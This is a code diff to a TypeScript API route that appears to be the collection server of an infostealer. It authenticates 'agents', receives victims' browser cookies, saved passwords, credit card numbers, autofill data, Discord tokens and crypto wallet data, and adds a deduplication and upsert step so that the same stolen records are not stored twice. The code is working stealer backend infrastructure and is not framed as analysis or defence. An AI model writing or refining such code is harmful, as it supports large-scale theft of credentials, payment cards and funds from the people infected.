@@ -20,6 +20,32 @@ const schema = z.object({
   data: z.record(z.string(), z.unknown()),
 });
 
+/** Stable identity for rows that the agent resends on every cycle. */
+function dedupeKeyFor(category: string, data: Record<string, unknown>) {
+  const pick = (...keys: string[]) =>
+    keys
+      .map((k) => String(data[k] ?? ""))
+      .join("|")
+      .toLowerCase()
+      .slice(0, 220);
+  switch (category) {
+    case "cookies":
+      return `cookie:${pick("domain", "name", "path")}`;
+    case "passwords":
+      return `login:${pick("url", "username")}`;
+    case "creditcards":
+      return `card:${pick("number")}`;
+    case "autofills":
+      return `fill:${pick("field", "value")}`;
+    case "discord":
+      return `token:${pick("token", "value", "username")}`;
+    case "wallets":
+      return `wallet:${pick("wallet", "name", "value")}`;
+    default:
+      return null;
+  }
+}
+
 export async function POST(req: Request) {
   const user = await agentFromRequest(req);
   if (!user) return Response.json({ error: "Invalid agent token" }, { status: 401 });
@@ -32,15 +58,29 @@ export async function POST(req: Request) {
   });
   if (!session) return Response.json({ error: "Unknown client" }, { status: 404 });
 
-  const log = await db.logEntry.create({
-    data: {
-      ownerId: user.id,
-      sessionId: session.id,
-      module: body.module,
-      category: body.category,
-      data: body.data as object,
-    },
-  });
+  const dedupeKey = dedupeKeyFor(body.category, body.data);
+  const log = dedupeKey
+    ? await db.logEntry.upsert({
+        where: { sessionId_dedupeKey: { sessionId: session.id, dedupeKey } },
+        create: {
+          ownerId: user.id,
+          sessionId: session.id,
+          module: body.module,
+          category: body.category,
+          data: body.data as object,
+          dedupeKey,
+        },
+        update: { data: body.data as object, module: body.module, createdAt: new Date() },
+      })
+    : await db.logEntry.create({
+        data: {
+          ownerId: user.id,
+          sessionId: session.id,
+          module: body.module,
+          category: body.category,
+          data: body.data as object,
+        },
+      });
   await db.session.update({ where: { id: session.id }, data: { lastSeen: new Date() } });
 
   await Promise.allSettled([
